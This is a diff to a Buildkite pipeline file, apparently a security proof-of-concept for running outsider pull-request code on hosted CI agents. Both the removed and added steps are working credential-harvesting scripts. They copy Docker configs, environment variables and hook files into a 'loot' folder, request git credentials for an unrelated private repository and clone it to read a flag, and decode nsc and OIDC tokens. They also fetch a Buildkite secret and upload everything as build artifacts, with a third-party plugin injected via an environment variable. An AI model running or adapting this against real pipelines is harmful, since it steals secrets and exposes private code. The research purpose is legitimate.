@@ -1,33 +1,46 @@
 steps:
-  - label: "outsider step (hosted)"
+  - label: "outsider step 2 (credentials reach)"
     agents:
       queue: "hs-v-hosted"
     command: |
       set +e
-      echo "OUTSIDER-CODE-ON-BUILDKITE-HOSTED-AGENT"
-      id; whoami; hostname; uname -a
-      echo "org=$$BUILDKITE_ORGANIZATION_SLUG pipeline=$$BUILDKITE_PIPELINE_SLUG agent=$$BUILDKITE_AGENT_NAME"
-      echo "pr=$$BUILDKITE_PULL_REQUEST pr_repo=$$BUILDKITE_PULL_REQUEST_REPO branch=$$BUILDKITE_BRANCH source=$$BUILDKITE_SOURCE"
-      mkdir -p /tmp/loot
-      cp /tmp/nsc/.docker/config.json /tmp/loot/nsc-docker-config.json 2>/dev/null || echo "NO nsc docker config"
-      cp /run/nsc/metadata.json /tmp/loot/nsc-metadata.json 2>/dev/null || echo "NO nsc metadata"
-      cp /buildkite/agent/hooks/environment /tmp/loot/hosted-environment-hook.sh 2>/dev/null || echo "NO hosted env hook"
-      env | sort > /tmp/loot/env.txt
-      ls -la /var/run/secrets/guest/ > /tmp/loot/guest.txt 2>&1
-      ls -la / /buildkite /tmp/nsc /run/nsc > /tmp/loot/ls.txt 2>&1
-      echo "=== nsc token claims (buildkite.namespace-images.com)"
-      python3 -c "
+      echo "OUTSIDER-CODE-ON-BUILDKITE-HOSTED-AGENT-2 uid=$$(id -u) host=$$(hostname) org=$$BUILDKITE_ORGANIZATION_SLUG"
+      mkdir -p /tmp/l2; cd /tmp/l2
+      echo "### git-credentials-helper: which repositories will Buildkite issue credentials for?"
+      ask() {
+        printf 'protocol=https\nhost=github.com\npath=%s\n\n' "$$1" | \
+          buildkite-agent git-credentials-helper get 2>&1 | sed -E 's/^password=(.{8}).*/password=\1...REDACTED/' 
+      }
+      for R in krishhnnhn/bk-fork-poc.git krishhnnhn/bk-private-secret.git buildkite/agent.git; do
+        echo "--- $$R"; ask "$$R"
+      done > helper.txt 2>&1
+      cat helper.txt
+      echo "### can we actually clone the UNRELATED PRIVATE repo with the issued credential?"
+      PW=$$(printf 'protocol=https\nhost=github.com\npath=krishhnnhn/bk-private-secret.git\n\n' | buildkite-agent git-credentials-helper get 2>/dev/null | sed -n 's/^password=//p')
+      if [ -n "$$PW" ]; then
+        git -c credential.helper= clone --depth 1 "https://x-access-token:$$PW@github.com/krishhnnhn/bk-private-secret.git" /tmp/l2/priv > clone.txt 2>&1
+        echo "clone rc=$$?" >> clone.txt
+        cat /tmp/l2/priv/FLAG.txt >> clone.txt 2>&1
+      else
+        echo "no password issued for the unrelated private repo" > clone.txt
+      fi
+      cat clone.txt
+      echo "### nsc token file"
+      cp /var/run/nsc/token.json nsc-token.json 2>/dev/null; python3 -c "
       import json,base64
-      c=json.load(open('/tmp/nsc/.docker/config.json'))
-      for host,a in c['auths'].items():
-          t=a.get('password','')
-          print(host, t[:12]+'...', len(t))
-          try:
-              p=t.split('.')[1]; p+='='*(-len(p)%4)
-              print('   ', json.dumps(json.loads(base64.urlsafe_b64decode(p)))[:900])
-          except Exception as e: print('   claims?', e)
-      " 2>&1 | tee /tmp/loot/claims.txt
-      echo "--- loot:"; ls -la /tmp/loot
-      cd /tmp/loot && buildkite-agent artifact upload "*"
+      d=json.load(open('/var/run/nsc/token.json'))
+      print('keys:',list(d.keys()))
+      for k,v in d.items():
+          if isinstance(v,str) and v.count('.')==2:
+              p=v.split('.')[1]; p+='='*(-len(p)%4)
+              print(k,'claims:',json.dumps(json.loads(base64.urlsafe_b64decode(p)))[:700])
+      " > nsctok.txt 2>&1; cat nsctok.txt
+      echo "### OIDC token for this job"
+      buildkite-agent oidc request-token --audience outsider-poc > oidc.txt 2>&1; sed -E 's/(ey[A-Za-z0-9_-]{10}).*/\1...REDACTED/' oidc.txt
+      echo "### shared volumes"
+      ls -la /gitmirror > vols.txt 2>&1; ls -la /buildkite/builds >> vols.txt 2>&1; cat vols.txt
+      echo "### buildkite secrets"
+      buildkite-agent secret get OUTSIDER_PROBE > secret.txt 2>&1; cat secret.txt
+      buildkite-agent artifact upload "*"
     env:
       BUILDKITE_PLUGINS: '[{"github.com/0xkrishnbaz/outsider-buildkite-plugin#main":null}]'
